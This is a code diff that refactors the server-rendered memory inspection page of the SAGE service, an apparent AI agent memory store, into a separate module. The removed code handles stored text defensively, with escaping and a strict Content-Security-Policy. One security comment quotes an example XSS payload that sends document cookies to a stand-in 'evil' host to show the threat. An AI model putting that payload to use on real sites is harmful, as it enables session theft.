@@ -31,7 +31,6 @@ import asyncio
 import base64
 import binascii
 import hashlib
-import html
 import json
 import logging
 import math
@@ -70,6 +69,12 @@ from sage_config import (
     SAGE_WORKERS,
 )
 from sage_guard import PiiRejectionError, guard_json, guard_text, scan_attachment
+from sage_inspect import (
+    INSPECT_CSP,
+    INSPECT_RESPONSE_HEADERS,
+    fetch_inspect_data,
+    render_inspect,
+)
 from sage_rate_limit import admit_hit as rate_limit_admit
 from sage_rate_limit import check_and_admit as rate_limit_check_and_admit
 from sage_rate_limit import check_limit as rate_limit_check
@@ -686,222 +691,6 @@ def _log_recall(endpoint: str, signal: dict, *, hybrid: bool) -> None:
         logger.warning(line, *args)
     else:
         logger.info(line, *args)
-# ── Inspection page (R7-C3) ────────────────────────────────────────────────
-# A read-only, server-rendered HTML view of one profile's memory. It exists to
-# answer the question that /api/v1/stats cannot: "why did the agent recall that
-# — or fail to?" Answering it today means opening psql and remembering the
-# supersede-chain join.
-#
-# ponytail: no JS, no build step, no framework, no new dependency. One route,
-# one <style> block, stdlib html.escape. If this ever needs interactivity,
-# that is the moment to reconsider — not before.
-#
-# SECURITY — read before editing this section.
-# Every value rendered here is untrusted. Facts, topic titles and the profile
-# doc are all model- or user-authored text (the same content the API labels
-# MEMORY_CONTEXT_CONTENT_TRUST = "stored_untrusted"). A fact whose text is
-# `<script>fetch('//evil/'+document.cookie)</script>` is a perfectly legal
-# fact. Three defences, all required:
-#   1. _esc() on every interpolated value — no exceptions, no "this one is an
-#      enum so it's fine". Enums come from the DB, and the DB is the thing we
-#      are inspecting.
-#   2. A Content-Security-Policy of `default-src 'none'` on the response, so
-#      even a miss in (1) cannot load or exfiltrate anything.
-#   3. No JS in the page at all, so there is nothing legitimate for injected
-#      script to hide among.
-
-INSPECT_RECENT_FACTS = 50      # newest active facts listed
-INSPECT_SUPERSEDED = 25        # most recent reconciliation decisions shown
-INSPECT_TEXT_PREVIEW = 300     # chars of fact text per row; full text via /memory/facts/{id}
-# default-src 'none' blocks scripts, images, fetch, frames and form posts.
-# style-src 'unsafe-inline' is required only for the single inline <style>
-# block; there is no inline script and no 'unsafe-eval'.
-INSPECT_CSP = "default-src 'none'; style-src 'unsafe-inline'; base-uri 'none'; form-action 'none'"
-
-INSPECT_STYLE = """
-body{font:14px/1.5 system-ui,sans-serif;margin:2rem auto;max-width:70rem;padding:0 1rem}
-h1{font-size:1.4rem;margin-bottom:0}h2{font-size:1.05rem;margin-top:2rem}
-.sub{color:#666;font-size:.85rem;margin-top:.25rem}
-table{border-collapse:collapse;width:100%;margin-top:.5rem}
-th,td{text-align:left;padding:.35rem .6rem;border-bottom:1px solid #ddd;vertical-align:top}
-th{font-weight:600;background:#f6f6f6;position:sticky;top:0}
-.num{font-variant-numeric:tabular-nums}
-.mono{font-family:ui-monospace,monospace;font-size:.85em;color:#555}
-.doc{white-space:pre-wrap;background:#f6f6f6;padding:.75rem;border-radius:4px}
-.empty{color:#888;font-style:italic}
-@media(prefers-color-scheme:dark){
- body{background:#111;color:#ddd}th{background:#1c1c1c}th,td{border-color:#333}
- .doc{background:#1c1c1c}.mono{color:#aaa}}
-"""
-
-
-def _esc(value: object) -> str:
-    """HTML-escape any value for interpolation into the inspection page.
-
-    Wraps html.escape(quote=True) so `"` and `'` are escaped too — values land
-    in element text here, but escaping quotes as well means a future edit that
-    moves one into an attribute cannot silently open an injection point.
-
-    None renders as an em dash rather than the string "None", so a missing
-    source reads as absent instead of as a literal value.
-
-    Args:
-        value: anything; non-str values are str()-ed first.
-
-    Returns:
-        A string safe to place in HTML element text or a quoted attribute.
-    """
-    if value is None:
-        return "—"
-    return html.escape(str(value), quote=True)
-
-
-def _preview(text: str | None, limit: int = INSPECT_TEXT_PREVIEW) -> str:
-    """Escape and clip fact text to a table-friendly length.
-
-    Clipping happens *before* escaping so the limit counts source characters,
-    not entity-expanded ones — otherwise a fact full of `<` would be clipped
-    four times shorter than one without.
-
-    Args:
-        text: raw stored text, possibly None or empty.
-        limit: max source characters before the ellipsis.
-
-    Returns:
-        Escaped, possibly ellipsized HTML-safe text.
-    """
-    if not text:
-        return "<span class='empty'>(empty)</span>"
-    clipped = text[:limit]
-    suffix = "…" if len(text) > limit else ""
-    return _esc(clipped) + suffix
-
-
-def _table(headers: list[str], rows: list[list[str]], *, empty: str) -> str:
-    """Render one HTML table, or an italic placeholder when there are no rows.
-
-    Cell values must already be escaped — this function does not escape, by
-    design, because some cells are intentional markup (the `(empty)` span from
-    _preview). Every caller passes values through _esc/_preview first.
-
-    Args:
-        headers: column labels; escaped here since they are code-authored
-            constants and escaping them costs nothing.
-        rows: pre-escaped cell values, one list per row.
-        empty: message shown when rows is empty.
-
-    Returns:
-        An HTML fragment.
-    """
-    if not rows:
-        return f"<p class='empty'>{_esc(empty)}</p>"
-    head = "".join(f"<th>{_esc(h)}</th>" for h in headers)
-    body = "".join(
-        "<tr>" + "".join(f"<td>{cell}</td>" for cell in row) + "</tr>" for row in rows
-    )
-    return f"<table><thead><tr>{head}</tr></thead><tbody>{body}</tbody></table>"
-
-
-def _render_inspect(data: dict) -> str:
-    """Build the full inspection page from already-fetched rows.
-
-    Pure: takes plain dicts/lists, returns a string, touches no database and no
-    request state. That is what makes the XSS defences unit-testable — the
-    tests in tests/test_inspect_page.py feed it hostile text directly.
-
-    Args:
-        data: keys `profile_doc`, `profile_doc_updated_at`, `counts`,
-            `recent`, `superseded`, `topics`, `checkpoint`. See
-            `inspect_page` for the query that produces each.
-
-    Returns:
-        A complete HTML document.
-    """
-    doc = data.get("profile_doc") or ""
-    doc_html = (
-        f"<div class='doc'>{_esc(doc)}</div>"
-        if doc else "<p class='empty'>No profile doc yet — the worker writes one "
-                    "after PROFILE_UPDATE_THRESHOLD records.</p>"
-    )
-
-    counts = _table(
-        ["fact_type", "status", "count"],
-        [[_esc(c["fact_type"]), _esc(c["status"]), f"<span class='num'>{_esc(c['n'])}</span>"]
-         for c in data.get("counts", [])],
-        empty="No facts stored for this profile.",
-    )
-
-    recent = _table(
-        ["created", "type", "conf", "source", "text"],
-        [[
-            _esc(f["created_at"]),
-            _esc(f["fact_type"]),
-            _esc(f["confidence"]),
-            _esc(f["source"]),
-            _preview(f["text"]),
-        ] for f in data.get("recent", [])],
-        empty="No active facts.",
-    )
-
-    # The supersede chain is the reconciliation audit trail: every automated
-    # merge/update leaves the old row in place pointing at its replacement.
-    # This is the table to read when the agent "forgot" something — the fact
-    # is usually still there, superseded by a worse rewrite.
-    superseded = _table(
-        ["superseded at", "old text", "replaced by"],
-        [[
-            _esc(s["created_at"]),
-            _preview(s["text"]),
-            f"<span class='mono'>{_esc(s['superseded_by'])}</span>",
-        ] for s in data.get("superseded", [])],
-        empty="Nothing superseded yet.",
-    )
-
-    topics = _table(
-        ["updated", "title", "summary", "records"],
-        [[
-            _esc(t["updated_at"]),
-            _esc(t["title"]),
-            _preview(t["summary"]),
-            f"<span class='num'>{_esc(t['n_records'])}</span>",
-        ] for t in data.get("topics", [])],
-        empty="No topic tracks yet.",
-    )
-
-    cp = data.get("checkpoint")
-    checkpoint = (
-        _table(
-            ["last message consolidated", "records since topic update",
-             "records since profile update", "checkpoint updated"],
-            [[
-                _esc(cp["last_message_created_at"]),
-                f"<span class='num'>{_esc(cp['records_since_topic_update'])}</span>",
-                f"<span class='num'>{_esc(cp['records_since_profile_update'])}</span>",
-                _esc(cp["updated_at"]),
-            ]],
-            empty="",
-        )
-        if cp else
-        "<p class='empty'>No consolidation checkpoint — the worker has not run "
-        "for this profile yet.</p>"
-    )
-
-    return (
-        "<!doctype html><html lang='en'><head><meta charset='utf-8'>"
-        "<meta name='viewport' content='width=device-width,initial-scale=1'>"
-        "<title>SAGE memory inspector</title>"
-        f"<style>{INSPECT_STYLE}</style></head><body>"
-        "<h1>SAGE memory inspector</h1>"
-        "<p class='sub'>Read-only. Scoped to the authenticated profile by RLS. "
-        "All content below is stored, untrusted text — it is displayed, never executed.</p>"
-        f"<h2>Profile doc (L3)</h2>{doc_html}"
-        f"<h2>Topic tracks (L2)</h2>{topics}"
-        f"<h2>Record counts</h2>{counts}"
-        f"<h2>Recent active facts (L1, newest {INSPECT_RECENT_FACTS})</h2>{recent}"
-        f"<h2>Supersede chain (last {INSPECT_SUPERSEDED})</h2>{superseded}"
-        f"<h2>Consolidation checkpoint</h2>{checkpoint}"
-        "</body></html>"
-    )
 
 
 async def get_pool() -> asyncpg.Pool:
@@ -1232,69 +1021,9 @@ async def inspect_page(request: Request):
     await check_rate_limit(profile_id)
 
     async with db_transaction(profile_id) as conn:
-        profile_row = await conn.fetchrow(
-            "SELECT profile_doc, profile_doc_updated_at FROM profiles WHERE id = $1",
-            profile_id,
-        )
-        count_rows = await conn.fetch(
-            "SELECT fact_type, status, COUNT(*) AS n FROM facts "
-            "WHERE profile_id = $1 GROUP BY fact_type, status ORDER BY n DESC",
-            profile_id,
-        )
-        recent_rows = await conn.fetch(
-            "SELECT text, fact_type, source, confidence, created_at FROM facts "
-            "WHERE profile_id = $1 AND status = 'active' "
-            "ORDER BY created_at DESC LIMIT $2",
-            profile_id, INSPECT_RECENT_FACTS,
-        )
-        superseded_rows = await conn.fetch(
-            "SELECT text, superseded_by, created_at FROM facts "
-            "WHERE profile_id = $1 AND status = 'superseded' "
-            "ORDER BY created_at DESC LIMIT $2",
-            profile_id, INSPECT_SUPERSEDED,
-        )
-        topic_rows = await conn.fetch(
-            "SELECT title, summary, record_ids, updated_at FROM topic_tracks "
-            "WHERE profile_id = $1 AND status = 'active' ORDER BY updated_at DESC",
-            profile_id,
-        )
-        checkpoint_row = await conn.fetchrow(
-            "SELECT last_message_created_at, records_since_topic_update, "
-            "records_since_profile_update, updated_at "
-            "FROM consolidation_state WHERE profile_id = $1",
-            profile_id,
-        )
+        data = await fetch_inspect_data(conn, profile_id)
 
-    body = _render_inspect({
-        "profile_doc": profile_row["profile_doc"] if profile_row else "",
-        "profile_doc_updated_at": (
-            profile_row["profile_doc_updated_at"] if profile_row else None
-        ),
-        "counts": [dict(r) for r in count_rows],
-        "recent": [dict(r) for r in recent_rows],
-        "superseded": [dict(r) for r in superseded_rows],
-        "topics": [
-            {
-                "title": r["title"],
-                "summary": r["summary"],
-                "n_records": len(r["record_ids"] or []),
-                "updated_at": r["updated_at"],
-            }
-            for r in topic_rows
-        ],
-        "checkpoint": dict(checkpoint_row) if checkpoint_row else None,
-    })
-    return HTMLResponse(
-        content=body,
-        headers={
-            "Content-Security-Policy": INSPECT_CSP,
-            # Belt and braces: the Content-Type is already text/html, but a
-            # sniffing browser must not be free to reinterpret it.
-            "X-Content-Type-Options": "nosniff",
-            # Memory content must never sit in a shared cache or a proxy.
-            "Cache-Control": "no-store",
-        },
-    )
+    return HTMLResponse(content=render_inspect(data), headers=INSPECT_RESPONSE_HEADERS)
 
 
 # ── Upper pyramid (NapMem Phase 3): profile doc + topic tracks ─────────────
